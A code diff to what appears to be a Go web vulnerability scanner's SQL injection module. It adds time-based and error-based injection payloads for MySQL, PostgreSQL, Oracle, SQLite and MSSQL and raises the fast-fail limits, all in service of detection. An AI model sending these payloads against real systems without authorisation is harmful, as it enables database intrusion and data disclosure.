@@ -47,6 +47,9 @@ func (r *Runner) runSQLi(ctx context.Context, target ScanTarget) []ModuleFinding
 	}
 	sqliPayloads := payloadsForClass(target.Payloads.Payloads, "sqli")
 	sqliPayloads = appendSQLiClassicFallbacks(sqliPayloads, r.cfg)
+	if r.cfg.FullModuleCoverage() || r.cfg.ScanIntensity != "fast" {
+		sqliPayloads = append(sqliPayloads, sqliFallbackPayloadSet...)
+	}
 	if len(timingBase.Samples) < 3 {
 		timingBase = r.calibrateTargetTimingForModule(ctx, "sqli", target)
 	}
@@ -59,9 +62,9 @@ func (r *Runner) runSQLi(ctx context.Context, target ScanTarget) []ModuleFinding
 	classicDelivered := 0
 	earlySignalFound := false
 
-	fastFailLimit := 6
+	fastFailLimit := 10
 	if isNumeric {
-		fastFailLimit = 10
+		fastFailLimit = 12
 	}
 
 	for idx, p := range sqliPayloads {
@@ -476,6 +479,7 @@ func sqliDynamicTimingPayloads(sleepSec int, dbHint string) []payloadgen.Payload
 	switch {
 	case strings.Contains(db, "mysql") || strings.Contains(db, "maria"):
 		add(timingblind.SQLiSleepPayload(sleepSec, "mysql"))
+		add(payloadgen.Payload{Value: fmt.Sprintf("1 AND SLEEP(%d)-- -", sleepSec), VulnClass: "sqli", Variant: "dynamic_sleep_numeric", ExpectedSignal: "timing_mysql_numeric", VerificationStrategy: "timing_differential"})
 	case strings.Contains(db, "mssql") || strings.Contains(db, "sql server"):
 		add(timingblind.SQLiSleepPayload(sleepSec, "mssql"))
 		add(payloadgen.Payload{Value: fmt.Sprintf("'; WAITFOR DELAY '0:0:%d'--", sleepSec), VulnClass: "sqli", Variant: "mssql_waitfor_delay", ExpectedSignal: "time_delay"})
@@ -483,12 +487,19 @@ func sqliDynamicTimingPayloads(sleepSec int, dbHint string) []payloadgen.Payload
 		add(payloadgen.Payload{Value: fmt.Sprintf("1; WAITFOR DELAY '0:0:%d'--", sleepSec), VulnClass: "sqli", Variant: "mssql_waitfor_delay_numeric", ExpectedSignal: "time_delay"})
 	case strings.Contains(db, "postgres"):
 		add(timingblind.SQLiPgSleepPayload(sleepSec))
+		add(payloadgen.Payload{Value: fmt.Sprintf("1 AND (SELECT pg_sleep(%d)) IS NULL-- -", sleepSec), VulnClass: "sqli", Variant: "dynamic_pg_sleep_numeric", ExpectedSignal: "timing_postgres_numeric", VerificationStrategy: "timing_differential"})
 	case strings.Contains(db, "oracle"):
 		add(timingblind.SQLiSleepPayload(sleepSec, "oracle"))
+		add(payloadgen.Payload{Value: fmt.Sprintf("1 AND 1=DBMS_PIPE.RECEIVE_MESSAGE('a',%d)", sleepSec), VulnClass: "sqli", Variant: "dynamic_oracle_pipe_numeric", ExpectedSignal: "timing_oracle_pipe", VerificationStrategy: "timing_differential"})
+	case strings.Contains(db, "sqlite"):
+		add(timingblind.SQLiSleepPayload(sleepSec, "sqlite"))
+		add(payloadgen.Payload{Value: fmt.Sprintf("1 AND 1=randomblob(%d)", sleepSec*20_000_000), VulnClass: "sqli", Variant: "dynamic_sqlite_numeric", ExpectedSignal: "timing_sqlite", VerificationStrategy: "timing_differential"})
 	default:
 		// Unknown database: test the top engines
 		add(timingblind.SQLiSleepPayload(sleepSec, "mysql"))
+		add(payloadgen.Payload{Value: fmt.Sprintf("1 AND SLEEP(%d)-- -", sleepSec), VulnClass: "sqli", Variant: "dynamic_sleep_numeric", ExpectedSignal: "timing_mysql_numeric", VerificationStrategy: "timing_differential"})
 		add(timingblind.SQLiPgSleepPayload(sleepSec))
+		add(payloadgen.Payload{Value: fmt.Sprintf("1 AND (SELECT pg_sleep(%d)) IS NULL-- -", sleepSec), VulnClass: "sqli", Variant: "dynamic_pg_sleep_numeric", ExpectedSignal: "timing_postgres_numeric", VerificationStrategy: "timing_differential"})
 		add(timingblind.SQLiSleepPayload(sleepSec, "mssql"))
 		add(payloadgen.Payload{Value: fmt.Sprintf("'; WAITFOR DELAY '0:0:%d'--", sleepSec), VulnClass: "sqli", Variant: "mssql_waitfor_delay", ExpectedSignal: "time_delay"})
 		add(payloadgen.Payload{Value: fmt.Sprintf("' AND 1=1; WAITFOR DELAY '0:0:%d'--", sleepSec), VulnClass: "sqli", Variant: "mssql_waitfor_delay_and", ExpectedSignal: "time_delay"})
@@ -617,13 +628,19 @@ var sqliFallbackPayloadSet = []payloadgen.Payload{
 	defaultPayload("sqli", "dynamic_single_quote", `'`, "sql_error"),
 	defaultPayload("sqli", "dynamic_double_quote", `"`, "sql_error"),
 	defaultPayload("sqli", "dynamic_parenthesized_quote", `')`, "sql_error"),
+	defaultPayload("sqli", "dynamic_double_paren_quote", `")`, "sql_error"),
+	defaultPayload("sqli", "dynamic_backslash", `\`, "sql_error"),
 	// MySQL Error-based
 	defaultPayload("sqli", "mysql_extractvalue", `' AND EXTRACTVALUE(1, CONCAT(0x7e, (SELECT version())))-- -`, "sql_error"),
+	defaultPayload("sqli", "mysql_dquote_extractvalue", `" AND EXTRACTVALUE(1, CONCAT(0x7e, (SELECT version())))-- -`, "sql_error"),
 	defaultPayload("sqli", "mysql_updatexml", `' AND UPDATEXML(1, CONCAT(0x7e, (SELECT version())), 1)-- -`, "sql_error"),
-	// PostgreSQL Error-based
+	defaultPayload("sqli", "mysql_gtid_subset", `' AND GTID_SUBSET(CONCAT(0x7e,(SELECT version()),0x7e),1)-- -`, "sql_error"),
+	// PostgreSQL / SQLite Error-based
 	defaultPayload("sqli", "pg_cast_error", `' AND (SELECT 1 FROM CAST((SELECT version()) AS INT))-- -`, "sql_error"),
+	defaultPayload("sqli", "sqlite_cast_error", `' AND 1=CAST((SELECT sqlite_version()) AS INT)-- -`, "sql_error"),
 	// MSSQL Error-based
 	defaultPayload("sqli", "mssql_convert_error", `' AND 1=CONVERT(INT, @@version)-- -`, "sql_error"),
+	defaultPayload("sqli", "mssql_dquote_convert_error", `" AND 1=CONVERT(INT, @@version)-- -`, "sql_error"),
 	// Oracle Error-based
 	defaultPayload("sqli", "oracle_ctxsys_error", `' AND 1=CTXSYS.DRITHSX.SN(1, (SELECT banner FROM v$version WHERE rownum=1))-- -`, "sql_error"),
 	// WAF Tampered
